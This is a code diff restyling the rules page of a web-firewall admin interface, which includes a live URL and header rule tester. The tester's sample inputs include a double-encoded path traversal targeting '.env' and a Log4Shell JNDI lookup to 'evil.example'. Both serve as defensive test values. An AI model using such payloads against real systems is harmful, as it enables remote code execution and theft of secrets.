@@ -10,30 +10,30 @@
   @resize.window="closeRuleMenu()"
 >
   <!-- Header Actions & Unified 3-Tab Bar -->
-  <div class="flex flex-wrap items-center justify-between gap-3 border-b border-base-content/10 pb-2">
-    <div role="tablist" class="tabs tabs-border">
-      <a role="tab" aria-selected="{{ 'true' if tab == 'url_rules' else 'false' }}" href="{{ url_for('ui.rules', tab='url_rules') }}" class="tab text-xs font-medium gap-1.5 {{ 'tab-active text-primary' if tab == 'url_rules' else 'text-base-content/65' }}">
-        URL Rules <span class="badge badge-xs badge-ghost font-mono tabular-nums">{{ total_url_rules }}</span>
+  <div class="flex flex-wrap items-center justify-between gap-3 border-b border-base-300">
+    <div role="tablist" class="tabs tabs-border -mb-px">
+      <a role="tab" aria-selected="{{ 'true' if tab == 'url_rules' else 'false' }}" href="{{ url_for('ui.rules', tab='url_rules') }}" class="tab text-xs font-medium gap-1.5 {{ 'tab-active text-primary' if tab == 'url_rules' else 'text-base-content/70' }}">
+        URL rules <span class="badge badge-xs badge-ghost font-mono tabular-nums">{{ total_url_rules }}</span>
       </a>
-      <a role="tab" aria-selected="{{ 'true' if tab == 'scenarios' else 'false' }}" href="{{ url_for('ui.rules', tab='scenarios') }}" class="tab text-xs font-medium gap-1.5 {{ 'tab-active text-primary' if tab == 'scenarios' else 'text-base-content/65' }}">
+      <a role="tab" aria-selected="{{ 'true' if tab == 'scenarios' else 'false' }}" href="{{ url_for('ui.rules', tab='scenarios') }}" class="tab text-xs font-medium gap-1.5 {{ 'tab-active text-primary' if tab == 'scenarios' else 'text-base-content/70' }}">
         Scenarios <span class="badge badge-xs badge-ghost font-mono tabular-nums">{{ total_scenarios }}</span>
       </a>
-      <a role="tab" aria-selected="{{ 'true' if tab == 'yaml' else 'false' }}" href="{{ url_for('ui.rules', tab='yaml', **{'from': (from_tab if tab == 'yaml' else tab)}) }}" class="tab text-xs font-medium font-mono {{ 'tab-active text-primary' if tab == 'yaml' else 'text-base-content/65' }}">
-        YAML Editor
+      <a role="tab" aria-selected="{{ 'true' if tab == 'yaml' else 'false' }}" href="{{ url_for('ui.rules', tab='yaml', **{'from': (from_tab if tab == 'yaml' else tab)}) }}" class="tab text-xs font-medium font-mono {{ 'tab-active text-primary' if tab == 'yaml' else 'text-base-content/70' }}">
+        YAML editor
       </a>
     </div>
 
-    <div class="flex flex-wrap items-center gap-2">
+    <div class="flex flex-wrap items-center gap-2 pb-2">
       {% if tab == 'url_rules' %}
       <button
         type="button"
         @click="toggleTester()"
         class="btn btn-sm gap-1.5"
-        :class="testerOpen ? 'btn-primary btn-soft border border-primary/30' : 'btn-ghost border border-base-content/15'"
+        :class="testerOpen ? 'btn-primary btn-soft border-primary/40' : ''"
         title="Test a sample request against active URL & header rules"
       >
-        {{ icon('sliders', 'w-3.5 h-3.5') }}
-        <span>Test Request</span>
+        {{ icon('sliders', 'w-3.5 h-3.5 stroke-[1.5]') }}
+        <span>Test request</span>
       </button>
       {% endif %}
 
@@ -41,36 +41,36 @@
         type="button"
         hx-get="{{ url_for('ui.partial_presets_modal') }}"
         hx-target="#rules-modal-slot"
-        class="btn btn-sm btn-ghost border border-base-content/15 gap-1.5"
+        class="btn btn-sm gap-1.5"
       >
-        {{ icon('package', 'w-3.5 h-3.5') }} Preset Packs
+        {{ icon('package', 'w-3.5 h-3.5 stroke-[1.5]') }} Preset packs
       </button>
       {% if tab == 'scenarios' %}
       <a
         href="{{ url_for('ui.new_scenario_page') }}"
         class="btn btn-sm btn-primary gap-1.5"
       >
-        {{ icon('plus', 'w-4 h-4') }} Add Scenario
+        {{ icon('plus', 'w-4 h-4 stroke-[1.5]') }} Add scenario
       </a>
       {% elif tab == 'url_rules' %}
       <a href="{{ url_for('ui.new_url_rule_page') }}" class="btn btn-sm btn-primary gap-1.5">
-        {{ icon('plus', 'w-4 h-4') }} Add URL Rule
+        {{ icon('plus', 'w-4 h-4 stroke-[1.5]') }} Add URL rule
       </a>
       {% endif %}
     </div>
   </div>
 
-  <!-- On-Demand Live URL Rule Tester (toggled from header button) -->
+  <!-- On-Demand Live URL Rule Tester -->
   {% if tab == 'url_rules' %}
-  <div x-show="testerOpen" x-cloak x-transition.opacity.duration.150ms class="bg-base-100 border border-primary/25 rounded-xl overflow-hidden">
-    <div class="px-5 py-3 flex items-center justify-between bg-base-200/40 border-b border-base-content/10">
+  <div x-show="testerOpen" x-cloak x-transition.opacity.duration.150ms class="card card-border bg-base-100 border-base-300 sg-accent-top">
+    <div class="px-5 py-3 flex items-center justify-between border-b border-base-300">
       <div class="flex items-center gap-2">
-        <span class="text-primary">{{ icon('sliders', 'w-4 h-4') }}</span>
-        <span class="text-sm font-semibold">Live URL &amp; Header Rule Tester</span>
-        <span class="text-xs text-base-content/50 hidden sm:inline">Preview 2-pass decoding, method/host scoping, and matching rules</span>
+        <span class="text-primary">{{ icon('sliders', 'w-4 h-4 stroke-[1.5]') }}</span>
+        <span class="sg-heading text-sm font-bold">Live URL &amp; header rule tester</span>
+        <span class="text-xs text-base-content/60 hidden sm:inline">Preview 2-pass decoding, method/host scoping, and matching rules</span>
       </div>
-      <button type="button" @click="toggleTester()" class="btn btn-ghost btn-xs btn-square text-base-content/55 hover:text-base-content" aria-label="Close rule tester">
-        {{ icon('x', 'w-3.5 h-3.5') }}
+      <button type="button" @click="toggleTester()" class="btn btn-ghost btn-xs btn-square text-base-content/60 hover:text-base-content" aria-label="Close rule tester">
+        {{ icon('x', 'w-3.5 h-3.5 stroke-[1.5]') }}
       </button>
     </div>
     <div class="p-5 space-y-4">
@@ -81,71 +81,71 @@
       >
         <div class="grid grid-cols-1 md:grid-cols-4 gap-3 items-end">
           <div class="grid grid-cols-3 gap-2">
-            <div>
-              <label for="rule-test-method" class="text-[11px] uppercase tracking-wider text-base-content/50">Method</label>
-              <select id="rule-test-method" name="method" class="select select-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+            <fieldset class="fieldset">
+              <label for="rule-test-method" class="label text-xs font-medium text-base-content/75">Method</label>
+              <select id="rule-test-method" name="method" class="select select-sm w-full bg-base-100 border-base-300 font-mono text-xs">
                 {% for m in ('GET', 'POST', 'PUT', 'PATCH', 'DELETE', 'HEAD', 'OPTIONS', 'TRACE') %}
                 <option value="{{ m }}">{{ m }}</option>
                 {% endfor %}
               </select>
-            </div>
-            <div class="col-span-2 min-w-0">
-              <label for="rule-test-host" class="text-[11px] uppercase tracking-wider text-base-content/50">Host</label>
-              <input id="rule-test-host" type="text" name="host" value="app.example.com" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-            </div>
+            </fieldset>
+            <fieldset class="fieldset col-span-2 min-w-0">
+              <label for="rule-test-host" class="label text-xs font-medium text-base-content/75">Host</label>
+              <input id="rule-test-host" type="text" name="host" value="app.example.com" class="input input-sm w-full bg-base-100 border-base-300 font-mono text-xs">
+            </fieldset>
           </div>
-          <div class="md:col-span-2">
-            <label for="rule-test-url" class="text-[11px] uppercase tracking-wider text-base-content/50">URL + Query</label>
-            <input id="rule-test-url" type="text" name="url" value="/%252e%252e/%252eenv?foo=bar" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-          </div>
-          <div class="flex gap-2">
-            <div class="flex-1 min-w-0">
-              <label for="rule-test-ua" class="text-[11px] uppercase tracking-wider text-base-content/50">User-Agent</label>
-              <input id="rule-test-ua" type="text" name="ua" value="Mozilla/5.0" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-            </div>
-            <button type="submit" class="btn btn-sm btn-neutral self-end">Test</button>
+          <fieldset class="fieldset md:col-span-2">
+            <label for="rule-test-url" class="label text-xs font-medium text-base-content/75">URL + query</label>
+            <input id="rule-test-url" type="text" name="url" value="/%252e%252e/%252eenv?foo=bar" class="input input-sm w-full bg-base-100 border-base-300 font-mono text-xs">
+          </fieldset>
+          <div class="flex gap-2 items-end">
+            <fieldset class="fieldset flex-1 min-w-0">
+              <label for="rule-test-ua" class="label text-xs font-medium text-base-content/75">User-Agent</label>
+              <input id="rule-test-ua" type="text" name="ua" value="Mozilla/5.0" class="input input-sm w-full bg-base-100 border-base-300 font-mono text-xs">
+            </fieldset>
+            <button type="submit" class="btn btn-sm bg-base-100 border-base-300 mb-0.5">Test</button>
           </div>
         </div>
 
         <div class="flex items-center justify-between">
-          <button type="button" @click="showHeaderTest = !showHeaderTest" class="text-xs text-primary hover:underline">
+          <button type="button" @click="showHeaderTest = !showHeaderTest" class="text-xs text-primary hover:underline cursor-pointer">
             <span x-text="showHeaderTest ? 'Hide advanced request inputs' : '+ Test header, client IP (Geo/ASN/CIDR), HTTP version, Content-Length & Cookie'"></span>
           </button>
         </div>
 
         <div x-show="showHeaderTest" x-cloak class="space-y-3">
           <div class="grid grid-cols-1 sm:grid-cols-3 gap-3">
-            <div>
-              <label for="rule-test-hdr-name" class="text-[11px] uppercase tracking-wider text-base-content/50">Header Name</label>
-              <input id="rule-test-hdr-name" type="text" name="header_name" placeholder="Referer" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-            </div>
-            <div class="sm:col-span-2">
-              <label for="rule-test-hdr-val" class="text-[11px] uppercase tracking-wider text-base-content/50">Header Value</label>
-              <input id="rule-test-hdr-val" type="text" name="header_value" placeholder="${jndi:ldap://evil.example/a}" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-            </div>
+            <fieldset class="fieldset">
+              <label for="rule-test-hdr-name" class="label text-xs font-medium text-base-content/75">Header name</label>
+              <input id="rule-test-hdr-name" type="text" name="header_name" placeholder="Referer" class="input input-sm w-full bg-base-100 border-base-300 font-mono text-xs">
+            </fieldset>
+            <fieldset class="fieldset sm:col-span-2">
+              <label for="rule-test-hdr-val" class="label text-xs font-medium text-base-content/75">Header value</label>
+              <input id="rule-test-hdr-val" type="text" name="header_value" placeholder="${jndi:ldap://evil.example/a}" class="input input-sm w-full bg-base-100 border-base-300 font-mono text-xs">
+            </fieldset>
           </div>
           <div class="grid grid-cols-1 md:grid-cols-4 gap-3">
-            <div>
-              <label for="rule-test-ip" class="text-[11px] uppercase tracking-wider text-base-content/50">Client IP (Geo/ASN/CIDR)</label>
-              <input id="rule-test-ip" type="text" name="client_ip" placeholder="203.0.113.10" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-            </div>
-            <div>
-              <label for="rule-test-proto" class="text-[11px] uppercase tracking-wider text-base-content/50">HTTP Version</label>
-              <select id="rule-test-proto" name="http_version" class="select select-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
+            <fieldset class="fieldset">
+              <label for="rule-test-ip" class="label text-xs font-medium text-base-content/75">Client IP (Geo/ASN/CIDR)</label>
+              <input id="rule-test-ip" type="text" name="client_ip" placeholder="203.0.113.10" class="input input-sm w-full bg-base-100 border-base-300 font-mono text-xs">
+            </fieldset>
+            <fieldset class="fieldset">
+              <label for="rule-test-proto" class="label text-xs font-medium text-base-content/75">HTTP version</label>
+              <select id="rule-test-proto" name="http_version" class="select select-sm w-full bg-base-100 border-base-300 font-mono text-xs">
                 <option value="HTTP/2.0" selected>HTTP/2.0</option>
                 <option value="HTTP/1.1">HTTP/1.1</option>
                 <option value="HTTP/1.0">HTTP/1.0</option>
                 <option value="HTTP/3.0">HTTP/3.0</option>
               </select>
-            </div>
-            <div>
-              <label for="rule-test-cl" class="text-[11px] uppercase tracking-wider text-base-content/50">Content-Length</label>
-              <input id="rule-test-cl" type="number" name="content_length" min="0" placeholder="0" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-            </div>
-            <div>
-              <label for="rule-test-cookie" class="text-[11px] uppercase tracking-wider text-base-content/50">Cookie Header</label>
-              <input id="rule-test-cookie" type="text" name="cookie" placeholder="session_id=abc" class="input input-sm w-full mt-1 bg-base-200 border border-base-content/10 font-mono text-xs">
-            </div>
+            </fieldset>
+            <fieldset class="fieldset">
+              <label for="rule-test-cl" class="label text-xs font-medium text-base-content/75">Content-Length</label>
+              <input id="rule-test-cl" type="number" name="content_length" min="0" placeholder="0" class="input input-sm w-full bg-base-100 border-base-300 font-mono text-xs">
+            </fieldset>
+            <fieldset class="fieldset">
+              <label for="rule-test-cookie" class="label text-xs font-medium text-base-content/75">Cookie header</label>
+              <input id="rule-test-cookie" type="text" name="cookie" placeholder="session_id=abc" class="input input-sm w-full bg-base-100 border-base-300 font-mono text-xs">
+            </fieldset>
           </div>
         </div>
       </form>
@@ -164,7 +164,7 @@
     hx-target="#rules-content-wrap"
     hx-indicator="#rules-loading"
     hx-trigger="change, refreshRules, keyup changed delay:250ms from:input[name='q']"
-    class="bg-base-100 border border-base-content/10 rounded-xl p-2.5 flex flex-wrap items-center gap-2"
+    class="rounded-box bg-base-100 border border-base-300 p-2.5 flex flex-wrap items-center gap-2"
   >
     <input type="hidden" name="tab" value="{{ tab }}">
     <input type="hidden" name="origin" :value="originFilter">
@@ -173,14 +173,16 @@
     <input type="hidden" name="per_page" value="{{ pg.per_page if pg else 25 }}">
 
     <!-- Origin Quick Pills -->
-    <div class="flex flex-wrap items-center gap-1 text-xs shrink-0">
+    <div role="tablist" aria-label="Rule origin filter" class="tabs tabs-box tabs-xs bg-base-200 p-0.5 shrink-0">
       {% for o_val, o_lbl in [('all', 'All'), ('custom', 'Custom'), ('builtin', 'Built-in'), ('modified', 'Modified')] %}
       {% if o_val != 'modified' or origin_counts.modified > 0 or origin_filter == 'modified' %}
       <button
         type="button"
+        role="tab"
+        :aria-selected="originFilter === '{{ o_val }}'"
         @click="setOrigin('{{ o_val }}')"
-        class="px-2.5 py-1 rounded-lg border text-xs font-medium transition-colors cursor-pointer inline-flex items-center gap-1.5"
-        :class="originFilter === '{{ o_val }}' ? 'bg-primary text-primary-content border-primary' : 'bg-base-200/70 text-base-content/70 border-base-content/10 hover:border-base-content/25'"
+        class="tab gap-1.5 text-xs"
+        :class="originFilter === '{{ o_val }}' ? 'tab-active' : 'text-base-content/70'"
       >
         <span>{{ o_lbl }}</span>
         <span class="font-mono tabular-nums text-[10px] opacity-80">{{ origin_counts[o_val] }}</span>
@@ -190,14 +192,14 @@
     </div>
 
     <!-- Search Input -->
-    <label class="input input-sm flex-1 min-w-[200px] bg-base-200 border-base-content/10 font-mono text-xs gap-2">
-      <span class="text-base-content/45 shrink-0">{{ icon('search', 'w-3.5 h-3.5') }}</span>
+    <label class="input input-sm flex-1 min-w-[200px] bg-base-100 border-base-300 font-mono text-xs gap-2">
+      <span class="text-base-content/50 shrink-0">{{ icon('search', 'w-3.5 h-3.5 stroke-[1.5]') }}</span>
       <input
         type="text"
         name="q"
         x-model="q"
         aria-label="Filter rules and scenarios"
-        placeholder="{{ 'Search rules by name, pack, pattern, host...' if tab == 'url_rules' else 'Search scenarios by name, pack, kind, host...' }}"
+        placeholder="{{ 'Search rules by name, pack, pattern, host…' if tab == 'url_rules' else 'Search scenarios by name, pack, kind, host…' }}"
         class="grow min-w-0"
       >
       <button
@@ -205,9 +207,9 @@
         x-show="q.length > 0"
         x-cloak
         @click="q = ''; triggerFilter(true)"
-        class="btn btn-ghost btn-xs btn-circle h-5 w-5 min-h-0 text-base-content/50 hover:text-base-content"
+        class="btn btn-ghost btn-xs btn-circle h-5 w-5 min-h-0 text-base-content/55 hover:text-base-content"
         aria-label="Clear search query"
-      >{{ icon('x', 'w-3 h-3') }}</button>
+      >{{ icon('x', 'w-3 h-3 stroke-[1.5]') }}</button>
     </label>
 
     <!-- Secondary Filters Popover (Category, Action, Status, Sort) -->
@@ -216,16 +218,16 @@
         type="button"
         @click="filtersOpen = !filtersOpen"
         class="btn btn-sm gap-1.5"
-        :class="(filtersOpen || secondaryFilterCount > 0) ? 'btn-primary btn-soft border border-primary/30' : 'btn-ghost border border-base-content/15'"
+        :class="(filtersOpen || secondaryFilterCount > 0) ? 'btn-primary btn-soft border-primary/40' : 'bg-base-100 border-base-300'"
         aria-haspopup="true"
         :aria-expanded="filtersOpen"
       >
-        {{ icon('sliders', 'w-3.5 h-3.5') }}
+        {{ icon('sliders', 'w-3.5 h-3.5 stroke-[1.5]') }}
         <span>Filters</span>
         <span
           x-show="secondaryFilterCount > 0"
           x-cloak
-          class="badge badge-xs badge-primary font-mono tabular-nums"
+          class="badge badge-xs badge-soft badge-info font-mono tabular-nums"
           x-text="secondaryFilterCount"
         ></span>
       </button>
@@ -234,75 +236,75 @@
         x-show="filtersOpen"
         x-cloak
         x-transition.opacity.duration.100ms
-        class="absolute right-0 mt-2 w-72 max-w-[calc(100vw-2rem)] bg-base-100 border border-base-content/15 rounded-xl shadow-2xl p-3.5 space-y-3 z-40 text-xs"
+        class="absolute right-0 mt-2 w-72 max-w-[calc(100vw-2rem)] bg-base-100 border border-base-300 rounded-box shadow-lg p-3.5 space-y-3 z-40 text-xs"
       >
-        <div class="flex items-center justify-between border-b border-base-content/10 pb-2">
-          <span class="font-semibold text-base-content">Filter &amp; Sort</span>
+        <div class="flex items-center justify-between border-b border-base-300 pb-2">
+          <span class="font-semibold text-base-content">Filter &amp; sort</span>
           <button
             type="button"
             x-show="hasActiveFilters"
             x-cloak
             @click="clearFilters()"
-            class="text-[11px] text-primary hover:underline"
+            class="text-[11px] text-primary hover:underline cursor-pointer"
           >Reset all</button>
         </div>
 
-        <div>
-          <label for="rules-filter-category" class="text-[11px] font-medium text-base-content/65">Category</label>
-          <select id="rules-filter-category" name="category" x-model="categoryFilter" aria-label="Filter by category" class="select select-sm w-full mt-1 bg-base-200 border-base-content/10 text-xs">
-            <option value="">All Categories</option>
+        <fieldset class="fieldset">
+          <label for="rules-filter-category" class="label text-xs font-medium text-base-content/75">Category</label>
+          <select id="rules-filter-category" name="category" x-model="categoryFilter" aria-label="Filter by category" class="select select-sm w-full bg-base-100 border-base-300 text-xs">
+            <option value="">All categories</option>
             {% for cat in categories %}
             <option value="{{ cat }}" {{ 'selected' if category_filter == cat }}>{{ cat }}</option>
             {% endfor %}
           </select>
-        </div>
+        </fieldset>
 
-        <div>
-          <label for="rules-filter-action" class="text-[11px] font-medium text-base-content/65">Action</label>
-          <select id="rules-filter-action" name="action" x-model="actionFilter" aria-label="Filter by action" class="select select-sm w-full mt-1 bg-base-200 border-base-content/10 text-xs">
-            <option value="">All Actions</option>
+        <fieldset class="fieldset">
+          <label for="rules-filter-action" class="label text-xs font-medium text-base-content/75">Action</label>
+          <select id="rules-filter-action" name="action" x-model="actionFilter" aria-label="Filter by action" class="select select-sm w-full bg-base-100 border-base-300 text-xs">
+            <option value="">All actions</option>
             {% if tab == 'url_rules' %}
-            {% for val, lbl in [('instant_ban', 'Instant Ban'), ('block_and_count', 'Block & Ban'), ('block', 'Block'), ('challenge', 'PoW Challenge'), ('allow', 'Allow'), ('log_only', 'Log Only')] %}
+            {% for val, lbl in [('instant_ban', 'Instant ban'), ('block_and_count', 'Block & ban'), ('block', 'Block'), ('challenge', 'PoW challenge'), ('allow', 'Allow'), ('log_only', 'Log only')] %}
             <option value="{{ val }}" {{ 'selected' if action_filter == val }}>{{ lbl }}</option>
             {% endfor %}
             {% else %}
-            {% for val, lbl in [('ban', 'Ban'), ('challenge', 'PoW Challenge'), ('log_only', 'Log Only')] %}
+            {% for val, lbl in [('ban', 'Ban'), ('challenge', 'PoW challenge'), ('log_only', 'Log only')] %}
             <option value="{{ val }}" {{ 'selected' if action_filter == val }}>{{ lbl }}</option>
             {% endfor %}
             {% endif %}
           </select>
-        </div>
+        </fieldset>
 
-        <div>
-          <label for="rules-filter-status" class="text-[11px] font-medium text-base-content/65">Status</label>
-          <select id="rules-filter-status" name="status" x-model="statusFilter" aria-label="Filter by status" class="select select-sm w-full mt-1 bg-base-200 border-base-content/10 text-xs">
-            {% for val, lbl in [('all', 'All Statuses'), ('enabled', 'Enforcing'), ('dry_run', 'Dry-Run'), ('disabled', 'Disabled')] %}
+        <fieldset class="fieldset">
+          <label for="rules-filter-status" class="label text-xs font-medium text-base-content/75">Status</label>
+          <select id="rules-filter-status" name="status" x-model="statusFilter" aria-label="Filter by status" class="select select-sm w-full bg-base-100 border-base-300 text-xs">
+            {% for val, lbl in [('all', 'All statuses'), ('enabled', 'Enforcing'), ('dry_run', 'Dry-run'), ('disabled', 'Disabled')] %}
             <option value="{{ val }}" {{ 'selected' if status_filter == val }}>{{ lbl }}</option>
             {% endfor %}
           </select>
-        </div>
+        </fieldset>
 
-        <div>
-          <label for="rules-filter-sort" class="text-[11px] font-medium text-base-content/65">Sort Order</label>
-          <select id="rules-filter-sort" name="sort" x-model="sortBy" aria-label="Sort order" class="select select-sm w-full mt-1 bg-base-200 border-base-content/10 text-xs">
-            {% for val, lbl in [('custom_first', 'Custom First'), ('hits_desc', 'Most Hits (24h)'), ('category', 'Category'), ('name', 'Name A–Z')] %}
+        <fieldset class="fieldset">
+          <label for="rules-filter-sort" class="label text-xs font-medium text-base-content/75">Sort order</label>
+          <select id="rules-filter-sort" name="sort" x-model="sortBy" aria-label="Sort order" class="select select-sm w-full bg-base-100 border-base-300 text-xs">
+            {% for val, lbl in [('custom_first', 'Custom first'), ('hits_desc', 'Most hits (24h)'), ('category', 'Category'), ('name', 'Name A–Z')] %}
             <option value="{{ val }}" {{ 'selected' if sort_by == val }}>{{ lbl }}</option>
             {% endfor %}
           </select>
-        </div>
+        </fieldset>
       </div>
     </div>
 
     <!-- View Mode (Grouped / Flat) -->
     <div class="flex items-center gap-1.5 shrink-0">
-      <div role="tablist" aria-label="View mode" class="tabs tabs-box tabs-xs bg-base-200 border border-base-content/10">
+      <div role="tablist" aria-label="View mode" class="tabs tabs-box tabs-xs bg-base-200 p-0.5">
         <button
           type="button"
           role="tab"
           :aria-selected="viewMode === 'grouped'"
           @click="setView('grouped')"
           class="tab text-[11px] font-medium"
-          :class="viewMode === 'grouped' ? 'tab-active' : 'text-base-content/65'"
+          :class="viewMode === 'grouped' ? 'tab-active' : 'text-base-content/70'"
         >Grouped</button>
         <button
           type="button"
@@ -310,12 +312,12 @@
           :aria-selected="viewMode === 'flat'"
           @click="setView('flat')"
           class="tab text-[11px] font-medium"
-          :class="viewMode === 'flat' ? 'tab-active' : 'text-base-content/65'"
+          :class="viewMode === 'flat' ? 'tab-active' : 'text-base-content/70'"
         >Flat</button>
       </div>
       <div x-show="viewMode === 'grouped'" class="hidden xl:flex items-center gap-0.5 text-[11px]">
-        <button type="button" @click="toggleAllGroups(true)" class="btn btn-ghost btn-xs text-[11px] text-base-content/60 hover:text-base-content px-1.5">Expand</button>
-        <button type="button" @click="toggleAllGroups(false)" class="btn btn-ghost btn-xs text-[11px] text-base-content/60 hover:text-base-content px-1.5">Collapse</button>
+        <button type="button" @click="toggleAllGroups(true)" class="btn btn-ghost btn-xs text-[11px] text-base-content/65 hover:text-base-content px-1.5">Expand</button>
+        <button type="button" @click="toggleAllGroups(false)" class="btn btn-ghost btn-xs text-[11px] text-base-content/65 hover:text-base-content px-1.5">Collapse</button>
       </div>
     </div>
 
@@ -324,10 +326,10 @@
       x-show="hasActiveFilters"
       x-cloak
       @click="clearFilters()"
-      class="btn btn-ghost btn-sm text-xs text-base-content/70 hover:text-base-content gap-1"
+      class="btn btn-ghost btn-sm text-xs text-base-content/75 hover:text-base-content gap-1"
       title="Reset all filters"
     >
-      {{ icon('x', 'w-3.5 h-3.5') }}
+      {{ icon('x', 'w-3.5 h-3.5 stroke-[1.5]') }}
       <span class="hidden sm:inline">Clear</span>
     </button>
 
@@ -352,39 +354,39 @@
     role="menu"
     aria-label="URL rule actions"
   >
-    <ul class="menu menu-xs bg-base-100 border border-base-content/15 rounded-box shadow-2xl p-1.5 gap-0.5">
+    <ul class="menu menu-xs bg-base-100 border border-base-300 rounded-box shadow-lg p-1.5 gap-0.5">
       <li class="menu-title px-2 py-1">
         <span class="font-mono text-[11px] text-base-content/75 truncate" x-text="ruleMenu.id"></span>
       </li>
       <li>
         <button type="button" @click="editMenuRule()" class="gap-2">
-          {{ icon('edit', 'w-3.5 h-3.5 text-base-content/60') }}
-          <span>Edit Rule (Form / YAML)</span>
+          {{ icon('edit', 'w-3.5 h-3.5 stroke-[1.5] text-base-content/65') }}
+          <span>Edit rule (form / YAML)</span>
         </button>
       </li>
       <li x-show="ruleMenu.resetUrl">
         <button type="button" @click="resetMenuRule()" class="gap-2 text-warning hover:bg-warning/15">
-          {{ icon('refresh', 'w-3.5 h-3.5') }}
-          <span>Reset to Default</span>
+          {{ icon('refresh', 'w-3.5 h-3.5 stroke-[1.5]') }}
+          <span>Reset to default</span>
         </button>
       </li>
       <li>
         <button type="button" @click="cloneMenuRule()" class="gap-2">
-          {{ icon('copy', 'w-3.5 h-3.5 text-base-content/60') }}
-          <span>Clone (Dry-Run)</span>
+          {{ icon('copy', 'w-3.5 h-3.5 stroke-[1.5] text-base-content/65') }}
+          <span>Clone (dry-run)</span>
         </button>
       </li>
       <li>
         <a :href="alertsUrlFor(ruleMenu.id)" @click="closeRuleMenu()" class="gap-2">
-          {{ icon('alert', 'w-3.5 h-3.5 text-base-content/60') }}
-          <span>View Triggered Alerts</span>
+          {{ icon('alert', 'w-3.5 h-3.5 stroke-[1.5] text-base-content/65') }}
+          <span>View triggered alerts</span>
         </a>
       </li>
-      <li class="my-1 border-t border-base-content/10 pointer-events-none"></li>
+      <li class="my-1 border-t border-base-300 pointer-events-none"></li>
       <li>
         <button type="button" @click="deleteMenuRule()" class="gap-2 text-error hover:bg-error/15">
-          {{ icon('trash', 'w-3.5 h-3.5') }}
-          <span>Delete Rule</span>
+          {{ icon('trash', 'w-3.5 h-3.5 stroke-[1.5]') }}
+          <span>Delete rule</span>
         </button>
       </li>
     </ul>
@@ -400,40 +402,40 @@
     role="region"
     aria-label="Bulk URL rule actions"
   >
-    <div class="bg-base-100/95 backdrop-blur-md border border-base-content/15 rounded-2xl shadow-2xl px-3.5 py-2.5 flex flex-wrap items-center gap-2">
-      <span class="badge badge-sm badge-neutral font-mono tabular-nums" x-text="selectedRuleCount + (selectedRuleCount === 1 ? ' rule' : ' rules')"></span>
+    <div class="bg-base-100 border border-base-300 rounded-box shadow-lg px-3.5 py-2.5 flex flex-wrap items-center gap-2">
+      <span class="badge badge-sm badge-soft badge-accent font-mono tabular-nums" x-text="selectedRuleCount + (selectedRuleCount === 1 ? ' rule' : ' rules')"></span>
 
       <div class="flex items-center gap-1">
         <button type="button" :disabled="bulkBusy" @click="runBulk('enable')" class="btn btn-xs btn-success btn-soft">Enable</button>
-        <button type="button" :disabled="bulkBusy" @click="runBulk('disable')" class="btn btn-xs btn-ghost border border-base-content/15">Disable</button>
-        <button type="button" :disabled="bulkBusy" @click="runBulk('dry_run_on')" class="btn btn-xs btn-warning btn-soft">Dry-Run</button>
+        <button type="button" :disabled="bulkBusy" @click="runBulk('disable')" class="btn btn-xs bg-base-100 border-base-300">Disable</button>
+        <button type="button" :disabled="bulkBusy" @click="runBulk('dry_run_on')" class="btn btn-xs btn-warning btn-soft">Dry-run</button>
         <button type="button" :disabled="bulkBusy" @click="runBulk('dry_run_off')" class="btn btn-xs btn-primary btn-soft">Enforce</button>
       </div>
 
-      <div class="h-4 w-px bg-base-content/15 hidden sm:block"></div>
+      <div class="h-4 w-px bg-base-300 hidden sm:block"></div>
 
       <div class="join">
         <select
           x-model="bulkRuleAction"
           aria-label="Bulk rule action"
-          class="join-item select select-xs bg-base-200 border-base-content/15 text-xs w-auto"
+          class="join-item select select-xs bg-base-100 border-base-300 text-xs w-auto"
         >
           <option value="allow">Allow</option>
           <option value="block">Block</option>
-          <option value="instant_ban">Instant Ban</option>
-          <option value="block_and_count">Block &amp; Ban</option>
-          <option value="challenge">PoW Challenge</option>
-          <option value="log_only">Log Only</option>
+          <option value="instant_ban">Instant ban</option>
+          <option value="block_and_count">Block &amp; ban</option>
+          <option value="challenge">PoW challenge</option>
+          <option value="log_only">Log only</option>
         </select>
-        <button type="button" :disabled="bulkBusy" @click="runBulk('set_action')" class="join-item btn btn-xs btn-ghost border border-base-content/15">Set</button>
+        <button type="button" :disabled="bulkBusy" @click="runBulk('set_action')" class="join-item btn btn-xs bg-base-100 border-base-300">Set</button>
       </div>
 
       <button type="button" :disabled="bulkBusy" @click="runBulk('delete')" class="btn btn-xs btn-error btn-soft gap-1">
-        {{ icon('trash', 'w-3 h-3') }}
+        {{ icon('trash', 'w-3 h-3 stroke-[1.5]') }}
         <span class="hidden sm:inline">Delete</span>
       </button>
 
-      <button type="button" @click="clearSelection()" class="btn btn-xs btn-ghost text-base-content/65 hover:text-base-content">Clear</button>
+      <button type="button" @click="clearSelection()" class="btn btn-xs btn-ghost text-base-content/70 hover:text-base-content">Clear</button>
     </div>
   </div>
   {% endif %}
@@ -744,9 +746,9 @@
           });
         };
         window.fairwayConfirm({
-          title: 'Reset to Default',
+          title: 'Reset to default',
           message: "Reset built-in rule '" + name + "' to its default configuration?",
-          confirmText: 'Reset',
+          confirmText: 'Reset rule',
           variant: 'warning',
           onConfirm: doReset,
         });
@@ -764,9 +766,9 @@
           });
         };
         window.fairwayConfirm({
-          title: 'Delete URL Rule',
+          title: 'Delete URL rule',
           message: "Delete URL rule '" + name + "' permanently?",
-          confirmText: 'Delete',
+          confirmText: 'Delete rule',
           variant: 'error',
           onConfirm: doDelete,
         });
@@ -808,9 +810,9 @@
         if (op === 'delete') {
           const msg = 'Delete ' + ids.length + ' selected URL ' + (ids.length === 1 ? 'rule' : 'rules') + ' permanently?';
           window.fairwayConfirm({
-            title: 'Delete Selected Rules',
+            title: 'Delete selected rules',
             message: msg,
-            confirmText: 'Delete',
+            confirmText: 'Delete rules',
             variant: 'error',
             onConfirm: executeBulk,
           });
